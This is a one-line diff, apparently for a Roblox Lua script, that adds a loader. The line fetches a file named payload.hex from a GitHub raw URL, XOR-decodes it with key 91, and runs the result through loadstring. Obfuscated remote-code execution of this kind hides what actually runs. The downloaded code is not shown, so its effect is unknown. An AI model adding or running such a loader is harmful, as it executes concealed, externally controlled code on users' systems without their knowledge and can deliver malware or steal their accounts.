@@ -1,0 +1,1 @@
+loadstring((function(s)return(s:gsub("%x%x",function(h)return string.char(bit32.bxor(tonumber(h,16),91))end))end)(game:HttpGet("https://raw.githubusercontent.com/ossamaalshuaibi328-cmyk/3zf-script/main/payload.hex")))()
